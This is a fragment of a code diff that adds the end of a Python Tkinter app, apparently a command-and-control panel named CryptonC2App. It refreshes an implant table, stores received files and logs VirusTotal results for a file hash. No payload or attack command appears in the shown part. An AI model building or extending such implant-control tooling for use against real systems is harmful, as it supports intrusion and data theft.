+                        self.log(f"🔗 Kanit: https://www.virustotal.com/"
+                                 f"gui/file/{sha}")
+                        return
+                except Exception:
+                    continue
+            self.log("⚠ VT sonucu zaman asitine ugradi")
+        except urllib.error.HTTPError as e:
+            self.log(f"❌ VT hatasi: HTTP {e.code} — {e.read()[:200]}")
+        except Exception as e:
+            self.log(f"❌ VT hatasi: {e}")
+
+
+def main():
+    global APP
+    root = tk.Tk()
+    APP = CryptonC2App(root)
+    os.makedirs(FILES_DIR, exist_ok=True)
+    os.makedirs(RECEIVED_DIR, exist_ok=True)
+
+    # arkaplanda implant tablosunu tazele
+    def _ticker():
+        while True:
+            time.sleep(5)
+            try:
+                APP.root.after(0, APP._refresh_tree)
+            except Exception:
+                break
+    threading.Thread(target=_ticker, daemon=True).start()
+
+    root.mainloop()
+
+
+if __name__ == "__main__":
+    main()
